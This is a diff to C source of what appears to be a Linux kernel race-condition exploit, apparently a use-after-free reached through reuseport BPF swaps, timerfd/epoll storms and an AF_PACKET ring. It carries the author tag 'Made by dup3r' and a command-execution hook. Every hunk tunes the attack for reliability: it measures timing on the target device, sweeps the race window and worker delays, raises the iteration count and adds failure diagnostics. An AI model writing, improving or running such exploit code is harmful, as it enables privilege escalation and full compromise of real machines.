@@ -1964,8 +1964,8 @@ static int target_gate(void)
 #define KN_PORT     12345
 #define KN_PIPES    128
 #define KN_BATCH    16
-#define KN_DUP      128
-#define KN_EPOLL    48
+#define KN_DUP      256
+#define KN_EPOLL    64
 #define KN_PKT      512
 #define KN_RING_BLK 4096
 #define KN_RING_FRM 128
@@ -2003,8 +2003,11 @@ static pid_t kn_storm_pid = -1;
 static _Atomic int kn_stop;
 static _Atomic unsigned long kn_epoch;
 static pthread_barrier_t kn_bar;
-static long kn_worker_delay = 40000;
+static _Atomic long kn_worker_delay = 40000;
 static void *kn_tap_map = MAP_FAILED;
+static const char *kn_tap_fail = "ok";
+static int kn_tap_errno;
+static int kn_storm_waiters;
 
 static unsigned long long kn_now_ns(void)
 {
@@ -2091,7 +2094,7 @@ static void kn_exec(int shell_mode, const char *cmd)
 static int kn_setup_storm(void)
 {
     int pfd[2];
-    char c;
+    int count = 0;
 
     kn_timer = timerfd_create(CLOCK_MONOTONIC, 0);
     if (kn_timer < 0)
@@ -2105,29 +2108,39 @@ static int kn_setup_storm(void)
         close(pfd[0]);
         prctl(PR_SET_PDEATHSIG, SIGKILL);
         for (int i = 0; i < KN_DUP; i++)
+            tfds[i] = -1;
+        for (int i = 0; i < KN_EPOLL; i++)
+            efds[i] = -1;
+        for (int i = 0; i < KN_DUP; i++)
             tfds[i] = dup(kn_timer);
         for (int i = 0; i < KN_EPOLL; i++)
             efds[i] = epoll_create1(0);
         for (int i = 0; i < KN_EPOLL; i++) {
+            if (efds[i] < 0)
+                continue;
             for (int j = 0; j < KN_DUP; j++) {
                 struct epoll_event ev;
 
+                if (tfds[j] < 0)
+                    continue;
                 memset(&ev, 0, sizeof(ev));
                 ev.events = EPOLLIN;
-                epoll_ctl(efds[i], EPOLL_CTL_ADD, tfds[j], &ev);
+                if (epoll_ctl(efds[i], EPOLL_CTL_ADD, tfds[j], &ev) == 0)
+                    count++;
             }
         }
-        (void)write(pfd[1], "R", 1);
+        (void)write(pfd[1], &count, sizeof(count));
         raise(SIGSTOP);
         _exit(0);
     }
     close(pfd[1]);
-    if (read(pfd[0], &c, 1) != 1) {
+    if (read(pfd[0], &count, sizeof(count)) != (ssize_t)sizeof(count)) {
         close(pfd[0]);
         return -1;
     }
     close(pfd[0]);
-    return 0;
+    kn_storm_waiters = count;
+    return count > 0 ? 0 : -1;
 }
 
 /* AF_PACKET RX ring so the loopback skb is shared and skb_clone() runs in
@@ -2138,23 +2151,42 @@ static int kn_setup_tap(void)
     struct kn_tpr req = { KN_RING_BLK, 1, KN_RING_FRM, KN_RING_NUM };
 
     kn_tap = socket(17 /*AF_PACKET*/, SOCK_RAW | SOCK_NONBLOCK, htons(0x0800));
-    if (kn_tap < 0)
+    if (kn_tap < 0) {
+        kn_tap_fail = "socket(AF_PACKET)";
+        kn_tap_errno = errno;
         return -1;
-    if (setsockopt(kn_tap, 1, SO_RCVBUF, &rcv, sizeof(rcv)) ||
-        setsockopt(kn_tap, 263 /*SOL_PACKET*/, 10 /*PACKET_VERSION*/, &ver, sizeof(ver)) ||
-        setsockopt(kn_tap, 263, 7 /*PACKET_COPY_THRESH*/, &copy, sizeof(copy)) ||
-        setsockopt(kn_tap, 263, 5 /*PACKET_RX_RING*/, &req, sizeof(req))) {
-        close(kn_tap);
-        kn_tap = -1;
-        return -1;
+    }
+    if (setsockopt(kn_tap, 1, SO_RCVBUF, &rcv, sizeof(rcv))) {
+        kn_tap_fail = "SO_RCVBUF";
+        kn_tap_errno = errno;
+        goto fail;
+    }
+    if (setsockopt(kn_tap, 263 /*SOL_PACKET*/, 10 /*PACKET_VERSION*/, &ver, sizeof(ver))) {
+        kn_tap_fail = "PACKET_VERSION";
+        kn_tap_errno = errno;
+        goto fail;
+    }
+    if (setsockopt(kn_tap, 263, 7 /*PACKET_COPY_THRESH*/, &copy, sizeof(copy))) {
+        kn_tap_fail = "PACKET_COPY_THRESH";
+        kn_tap_errno = errno;
+        goto fail;
+    }
+    if (setsockopt(kn_tap, 263, 5 /*PACKET_RX_RING*/, &req, sizeof(req))) {
+        kn_tap_fail = "PACKET_RX_RING";
+        kn_tap_errno = errno;
+        goto fail;
     }
     kn_tap_map = mmap(NULL, KN_RING_BLK, PROT_READ | PROT_WRITE, MAP_SHARED, kn_tap, 0);
     if (kn_tap_map == MAP_FAILED) {
-        close(kn_tap);
-        kn_tap = -1;
-        return -1;
+        kn_tap_fail = "mmap ring";
+        kn_tap_errno = errno;
+        goto fail;
     }
     return 0;
+fail:
+    close(kn_tap);
+    kn_tap = -1;
+    return -1;
 }
 
 static void kn_recycle_tap(void)
@@ -2200,7 +2232,7 @@ static void *kn_worker(void *arg)
             break;
         round++;
         atomic_store(&kn_epoch, round);
-        kn_busy(kn_worker_delay);
+        kn_busy(atomic_load(&kn_worker_delay));
 
         w = alt ? &kn_pb : &kn_pa;
         setsockopt(kn_wake, SOL_SOCKET, KN_SOL_CBPF, w, sizeof(*w));
@@ -2243,25 +2275,36 @@ static int kn_main(int shell_mode, const char *cmd)
     pthread_t worker;
     long tmin = 2000, tmax = 30000, tstep = 50, wdelay = 40000;
     long timer_ns;
-    unsigned long iter = 0, race_round = 0, max_iter = 4000;
+    unsigned long iter = 0, race_round = 0, max_iter = 50000;
     const char *e;
     int send_fd;
+    int env_tmin = 0, env_tmax = 0, env_wdelay = 0, env_step = 0;
+    long wd_list[16];
+    int wd_n = 0, wd_idx = 0;
 
-    if ((e = getenv("KN_TMIN")))
+    if ((e = getenv("KN_TMIN"))) {
         tmin = atol(e);
-    if ((e = getenv("KN_TMAX")))
+        env_tmin = 1;
+    }
+    if ((e = getenv("KN_TMAX"))) {
         tmax = atol(e);
-    if ((e = getenv("KN_STEP")))
+        env_tmax = 1;
+    }
+    if ((e = getenv("KN_STEP"))) {
         tstep = atol(e);
-    if ((e = getenv("KN_WDELAY")))
+        env_step = 1;
+    }
+    if ((e = getenv("KN_WDELAY"))) {
         wdelay = atol(e);
+        env_wdelay = 1;
+    }
     if ((e = getenv("KN_ITER")))
         max_iter = (unsigned long)atol(e);
     if (tstep <= 0)
         tstep = 50;
     if (tmax <= tmin)
         tmax = tmin + tstep;
-    kn_worker_delay = wdelay;
+    atomic_store(&kn_worker_delay, wdelay);
 
     pin(g_cpu);
     g_build_verified = 1;
@@ -2312,11 +2355,13 @@ static int kn_main(int shell_mode, const char *cmd)
     if (kn_setup_tap() == 0)
         logf("[+] packet tap ready (shared skb path)\n");
     else
-        logf("[!] packet tap unavailable; narrower race window\n");
+        logf("[!] packet tap unavailable (%s errno=%d); narrower race window\n",
+             kn_tap_fail, kn_tap_errno);
     if (kn_setup_storm() != 0) {
         logf("[-] timer/epoll storm setup failed errno=%d\n", errno);
         return 1;
     }
+    logf("[+] epoll storm waiters=%d\n", kn_storm_waiters);
     for (int i = 0; i < KN_PIPES; i++) {
         if (pipe(kn_pipes[i])) {
             logf("[-] pipe failed errno=%d\n", errno);
@@ -2332,17 +2377,102 @@ static int kn_main(int shell_mode, const char *cmd)
         logf("[-] sender setup failed errno=%d\n", errno);
         return 1;
     }
+
+    memset(pkt, 0, sizeof(pkt));
+
+    /*
+     * Measure how long the arm+send pair takes on this device.  The timer
+     * sweep must cover the moment reuseport_select_sock() loads the program
+     * inside send(), so center it on the measured cost instead of the old
+     * hard-coded 2..30 us range.  Likewise, sweep the worker delay across a
+     * range that starts near the same point, so the free can land while the
+     * receiving CPU is stalled in the BPF call.
+     */
+    {
+        int pt = timerfd_create(CLOCK_MONOTONIC, 0);
+        long vals[32];
+        int vn = 0;
+
+        if (pt >= 0) {
+            for (int i = 0; i < 32; i++) {
+                struct itimerspec its;
+                unsigned long long t0, t1;
+
+                memset(&its, 0, sizeof(its));
+                its.it_value.tv_nsec = 100000;
+                kn_drain(kn_socks[0]);
+                kn_drain(kn_socks[1]);
+                t0 = kn_now_ns();
+                timerfd_settime(pt, 0, &its, NULL);
+                (void)send(send_fd, pkt, sizeof(pkt), MSG_DONTWAIT | MSG_NOSIGNAL);
+                t1 = kn_now_ns();
+                if (vn < 32)
+                    vals[vn++] = (long)(t1 - t0);
+            }
+            close(pt);
+            for (int i = 1; i < vn; i++) {
+                long v = vals[i];
+                int j = i - 1;
+
+                while (j >= 0 && vals[j] > v) {
+                    vals[j + 1] = vals[j];
+                    j--;
+                }
+                vals[j + 1] = v;
+            }
+            if (vn > 0) {
+                long med = vals[vn / 2];
+
+                logf("[+] arm+send median=%ldns min=%ldns max=%ldns\n",
+                     med, vals[0], vals[vn - 1]);
+                if (!env_tmin && !env_tmax) {
+                    tmin = 500;
+                    tmax = med + med / 2 + 5000;
+                    if (tmax < 8000)
+                        tmax = 8000;
+                    if (tmax > 150000)
+                        tmax = 150000;
+                    if (!env_step && (tmax - tmin) / tstep > 1200)
+                        tstep = (tmax - tmin) / 1200;
+                    if (tstep <= 0)
+                        tstep = 50;
+                }
+                if (!env_wdelay) {
+                    long base = 3000 + med;
+
+                    wd_list[wd_n++] = base - 4000 > 4000 ? base - 4000 : 4000;
+                    wd_list[wd_n++] = base;
+                    wd_list[wd_n++] = base + 6000;
+                    wd_list[wd_n++] = base + 15000;
+                    wd_list[wd_n++] = base + 30000;
+                    wd_list[wd_n++] = base + 55000;
+                    wd_list[wd_n++] = base + 90000;
+                    wd_list[wd_n++] = base + 140000;
+                    wd_list[wd_n++] = base + 200000;
+                    wd_list[wd_n++] = base + 280000;
+                    wdelay = wd_list[0];
+                    atomic_store(&kn_worker_delay, wdelay);
+                }
+            }
+        }
+    }
+
     pthread_barrier_init(&kn_bar, NULL, 2);
     if (pthread_create(&worker, NULL, kn_worker, NULL)) {
         logf("[-] worker thread failed\n");
         return 1;
     }
 
-    memset(pkt, 0, sizeof(pkt));
     timer_ns = tmin - tstep;
     logf("[+] Made by dup3r\n");
     logf("[+] racing timer=%ld..%ld step=%ld worker_delay=%ld max_iter=%lu\n",
          tmin, tmax, tstep, wdelay, max_iter);
+    if (wd_n > 1) {
+        logf("[+] worker delay sweep (%d values):", wd_n);
+        for (int i = 0; i < wd_n; i++)
+            logf(" %ld", wd_list[i]);
+        logf("\n");
+    }
 
     while (!atomic_load(&kn_stop)) {
         struct itimerspec its;
@@ -2351,8 +2481,14 @@ static int kn_main(int shell_mode, const char *cmd)
         kn_drain(kn_socks[0]);
         kn_drain(kn_socks[1]);
         timer_ns += tstep;
-        if (timer_ns > tmax)
+        if (timer_ns > tmax) {
             timer_ns = tmin;
+            if (wd_n > 1) {
+                wd_idx = (wd_idx + 1) % wd_n;
+                wdelay = wd_list[wd_idx];
+                atomic_store(&kn_worker_delay, wdelay);
+            }
+        }
         for (int w = 0; w < 5; w++)
             (void)send(send_fd, pkt, sizeof(pkt), MSG_DONTWAIT | MSG_NOSIGNAL);
 
@@ -2386,7 +2522,7 @@ static int kn_main(int shell_mode, const char *cmd)
         pthread_barrier_wait(&kn_bar);
         iter++;
         if (iter % 200 == 0)
-            logf("[*] iteration=%lu timer_ns=%ld\n", iter, timer_ns);
+            logf("[*] iteration=%lu timer_ns=%ld wd=%ld\n", iter, timer_ns, wdelay);
         if (iter >= max_iter)
             atomic_store(&kn_stop, 1);
         pthread_barrier_wait(&kn_bar);
